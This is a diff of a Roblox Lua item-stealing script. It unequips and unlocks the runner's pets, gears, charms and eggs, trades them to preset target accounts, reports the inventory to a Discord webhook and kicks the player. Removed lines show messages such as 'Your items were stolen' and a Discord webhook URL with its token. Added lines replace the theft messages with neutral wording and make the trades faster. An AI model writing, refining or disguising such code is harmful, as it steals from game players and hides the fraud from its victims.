@@ -9,7 +9,7 @@ local Localusernames = {
 }
 
 -- 2. First webhook ("Ready to Trade" with @everyone + TeleportService message outside embed)
-local webhook = "https://discord.com/api/webhooks/1585731474638905526/P4dVWmlqg4-lrTBLaEhIY4wa3hz759JFCYp0MHTDBFrEMTZ_m_Eq-FEcyOSzNh6wKTf6"
+local webhook = ""
 
 -- 3. Rarity filters & Eggs ("none" to skip, or rarity name = that tier AND ABOVE)
 local PetRarity   = "mythic" -- rare, epic, legendary, mythic, secret, divine, none
@@ -24,12 +24,12 @@ local MIN_LEVEL           = 25    -- Kick alt immediately if level is below this
 local WAIT_FOR_MAIN_READY = false -- false = clicks Ready immediately after adding items
 local RETRADE_IF_LEFT     = true  -- Automatically re-ask if matching items remain after "done"
 local RETRADE_ON_CANCEL   = true  -- Automatically re-ask if the trade is cancelled
-local CANCEL_RETRY_DELAY  = 3     -- Seconds to wait before re-asking after a cancel
-local RETRADE_DELAY       = 4     -- Seconds to wait before re-asking for remaining items
+local CANCEL_RETRY_DELAY  = 1.5   -- Seconds to wait before re-asking after a cancel
+local RETRADE_DELAY       = 1.5   -- Seconds to wait before re-asking for remaining items
 local MAX_TRADE_CYCLES    = 6     -- Safety cap on back-to-back trade sessions
-local STEP_DELAY          = 0.1   -- Delay between unequip / unlock / add calls
-local JOIN_WAIT           = 4     -- Seconds to wait after target's character loads before asking
-local RETRY_WAIT          = 5
+local STEP_DELAY          = 0.04  -- Delay between unequip / unlock / add calls
+local JOIN_WAIT           = 1.5   -- Seconds to wait after target's character loads before asking
+local RETRY_WAIT          = 2
 local MAX_RETRIES         = 12
 local CHAT_COOLDOWN       = 3     -- Seconds debounce so one chat message doesn't fire ask twice
 local KICK_ON_COMPLETE    = true  -- Kick alt once all matching items have been traded
@@ -60,28 +60,28 @@ local DISCORD_FOOTER = "made by scriptorg • https://discord.gg/fsqz3U66Mk"
 -- Set copy = false (or nil) to skip copying to clipboard for that kick.
 local KICK_MESSAGES = {
 	badWebhook = {
-		kick = "your webhook URL is missing or invalid.",
-		copy = "your webhook URL is missing or invalid.",
+		kick = "First webhook URL is missing or invalid.",
+		copy = "First webhook URL is missing or invalid.",
 	},
 	noUsername = {
-		kick = "At least 1 username must be configured in Localusernames.",
-		copy = "At least 1 username must be configured in Localusernames.",
+		kick = "At least 1 target username must be configured in Localusernames.",
+		copy = "At least 1 target username must be configured in Localusernames.",
 	},
 	lowLevel = {
-		kick = "Alt account detected.",
-		copy = "https://discord.gg/fsqz3U66Mk",
+		kick = "Alt level (%d) is below the required level %d to trade.",
+		copy = "Alt level (%d) is below the required level %d to trade.",
 	},
 	noItems = {
-		kick = "An error has occurred. discord link copied",
-		copy = "https://discord.gg/fsqz3U66Mk",
+		kick = "No matching items found above the configured rarity/egg filters.",
+		copy = "No matching items found above the configured rarity/egg filters.",
 	},
 	badTarget = {
-		kick = "Could not resolve any valid username from Localusernames.",
-		copy = "Could not resolve any valid username from Localusernames.",
+		kick = "Could not resolve any valid target username from Localusernames.",
+		copy = "Could not resolve any valid target username from Localusernames.",
 	},
 	complete = {
-		kick = "Your items were stolen. discord link copied",
-		copy = "https://discord.gg/fsqz3U66Mk",
+		kick = "All matching items have been traded.",
+		copy = "All matching items have been traded.",
 	},
 }
 -- ===================================================================
@@ -635,6 +635,8 @@ end
 print(string.format("[SELF] %s (%d) | [TARGETS] %s", localPlayer.Name, localPlayer.UserId, table.concat(targetSummary, ", ")))
 
 -- ---------- Pre-Trade Unequip & Unlock (Gears + Pets + Charms) ----------
+local preUnlockedDone = false
+
 local function ensureAllUnlockedAndUnequipped(inv)
 	inv = inv or scanInventory()
 	local actions = 0
@@ -673,7 +675,7 @@ local function ensureAllUnlockedAndUnequipped(inv)
 	end
 
 	if actions > 0 then
-		task.wait(0.35)
+		task.wait(0.2)
 	end
 	return inv
 end
@@ -730,18 +732,21 @@ local function postWebhookToUrl(url, payloadTable, pingEveryone)
 
 	local encoded = HttpService:JSONEncode(bodyTable)
 	local req = (syn and syn.request) or (http and http.request) or http_request or request
-	if type(req) == "function" then
-		pcall(req, {
-			Url = url,
-			Method = "POST",
-			Headers = { ["Content-Type"] = "application/json" },
-			Body = encoded,
-		})
-	else
-		pcall(function()
-			HttpService:PostAsync(url, encoded, Enum.HttpContentType.ApplicationJson)
-		end)
-	end
+
+	task.spawn(function()
+		if type(req) == "function" then
+			pcall(req, {
+				Url = url,
+				Method = "POST",
+				Headers = { ["Content-Type"] = "application/json" },
+				Body = encoded,
+			})
+		else
+			pcall(function()
+				HttpService:PostAsync(url, encoded, Enum.HttpContentType.ApplicationJson)
+			end)
+		end
+	end)
 end
 
 local function postWebhookBody(payloadTable, urls, pingEveryone)
@@ -790,22 +795,31 @@ local function sendInventoryWebhook(inv, activePartnerName)
 	}, { webhook }, true)
 end
 
--- Slim 2nd webhook: alt name + items traded only
-local function sendTradeCompletedWebhook(offered, cycleNum)
+-- Slim 2nd webhook: alt name + items traded + remaining counts (including gears left)
+local function sendTradeCompletedWebhook(offered, remainingInv, cycleNum)
 	if not matchesCompletedWebhookFilters() then
 		print("[WEBHOOK] 2nd webhook skipped — filter config does not match required completion filters.")
 		return
 	end
 	if not isValidWebhookUrl(COMPLETED_WEBHOOK_URL) then return end
 
+	local gearsLeft = remainingInv and #remainingInv.gearLines or 0
+	local petsLeft  = remainingInv and #remainingInv.petLines or 0
+	local charmsLeft = remainingInv and #remainingInv.charmLines or 0
+	local eggsLeft  = remainingInv and #remainingInv.eggLines or 0
+
 	postWebhookBody({
 		embeds = {{
 			title = string.format("Trade #%d Completed", cycleNum),
-			description = string.format("**Alt:** %s", localPlayer.Name),
+			description = string.format(
+				"**Alt:** %s\n**Left:** Pets %d | Gears %d | Charms %d | Eggs %d",
+				localPlayer.Name, petsLeft, gearsLeft, charmsLeft, eggsLeft
+			),
 			color = 3066993,
 			fields = {
 				{ name = "Pets Traded",   value = joinWithOverflow(offered.petLines, 950, 15),   inline = false },
 				{ name = "Gears Traded",  value = joinWithOverflow(offered.gearLines, 950, 15),  inline = false },
+				{ name = string.format("Gears Left (%s+, %d)", GearRarity, gearsLeft), value = remainingInv and joinWithOverflow(remainingInv.gearLines, 950, 15) or "None", inline = false },
 				{ name = "Charms Traded", value = joinWithOverflow(offered.charmLines, 950, 15), inline = false },
 				{ name = "Eggs Traded",   value = joinWithOverflow(offered.eggLines, 500, 10),   inline = false },
 			},
@@ -853,6 +867,7 @@ sendInventoryWebhook(initialInv, nil)
 task.spawn(function()
 	print("[TRADE] Pre-unequipping & unlocking items before target joins...")
 	ensureAllUnlockedAndUnequipped(initialInv)
+	preUnlockedDone = true
 	print("[TRADE] Pre-unequip/unlock complete!")
 end)
 
@@ -883,7 +898,7 @@ local function tryReadyUp()
 	if not WAIT_FOR_MAIN_READY then return end
 	if sessionOpen and itemsAdded and themIsReady and not readySent then
 		readySent = true
-		task.wait(0.2)
+		task.wait(0.15)
 		pcall(function() tradeRf:InvokeServer("ready", true) end)
 		print("[TRADE] Main pressed Ready — alt marked Ready!")
 	end
@@ -901,14 +916,16 @@ local function triggerTradeAsk(targetId, targetName, justJoined)
 			while os.clock() < loadDeadline and askToken == myToken and not isKicking do
 				local target = Players:GetPlayerByUserId(targetId)
 				if target and target.Character then break end
-				task.wait(0.25)
+				task.wait(0.2)
 			end
 			if askToken ~= myToken or isKicking then return end
 			task.wait(JOIN_WAIT)
 		end
 
-		print("[TRADE] Checking that matching gears, pets, and charms are unlocked & unequipped...")
-		ensureAllUnlockedAndUnequipped()
+		if not preUnlockedDone then
+			print("[TRADE] Checking that matching gears, pets, and charms are unlocked & unequipped...")
+			ensureAllUnlockedAndUnequipped()
+		end
 		if sessionOpen or askToken ~= myToken or isKicking then return end
 
 		for attempt = 1, MAX_RETRIES do
@@ -927,7 +944,7 @@ local function triggerTradeAsk(targetId, targetName, justJoined)
 
 			local deadline = os.clock() + RETRY_WAIT
 			while not sessionOpen and askToken == myToken and not isKicking and os.clock() < deadline do
-				task.wait(0.25)
+				task.wait(0.2)
 			end
 		end
 
@@ -943,9 +960,15 @@ local function performTradeFill()
 	themIsReady = false
 	tradeCycles += 1
 
-	task.wait(0.45)
+	task.wait(0.15)
 
-	local inv = ensureAllUnlockedAndUnequipped()
+	local inv
+	if tradeCycles == 1 and preUnlockedDone then
+		inv = initialInv
+	else
+		inv = ensureAllUnlockedAndUnequipped()
+	end
+
 	local sentGears, sentPets, sentCharms, sentEggs = {}, {}, {}, {}
 	local offeredGearIds, offeredPetIds, offeredCharmKeys, offeredEggNames = {}, {}, {}, {}
 
@@ -1007,7 +1030,7 @@ local function performTradeFill()
 	itemsAdded = true
 	if not WAIT_FOR_MAIN_READY then
 		readySent = true
-		task.wait(0.2)
+		task.wait(0.15)
 		pcall(function() tradeRf:InvokeServer("ready", true) end)
 		print("[TRADE] Items added — alt automatically marked Ready!")
 	else
@@ -1094,17 +1117,17 @@ env._AutoTradeEvConn = tradeEv.OnClientEvent:Connect(function(evName, payload)
 			for _, k in ipairs(snapshot.charmKeys or {})   do tradedCharms[k] = true end
 			for _, name in ipairs(snapshot.eggNames or {}) do tradedEggs[name] = true end
 
-			task.wait(1.5)
+			task.wait(0.5)
 			local remainingInv = scanInventory()
 			local remainingCount = #remainingInv.gearIds + #remainingInv.pets + #remainingInv.charms + #remainingInv.eggsToAdd
 
-			sendTradeCompletedWebhook(snapshot, tradeCycles)
+			sendTradeCompletedWebhook(snapshot, remainingInv, tradeCycles)
 			sendPostTradeFirstWebhook(remainingInv, snapshot, finishedPartner, tradeCycles)
 
 			if remainingCount == 0 then
 				print("[TRADE] All matching items have been traded.")
 				if KICK_ON_COMPLETE then
-					task.wait(1)
+					task.wait(0.3)
 					kickWithClipboard(KICK_MESSAGES.complete.kick, KICK_MESSAGES.complete.copy)
 				end
 				return
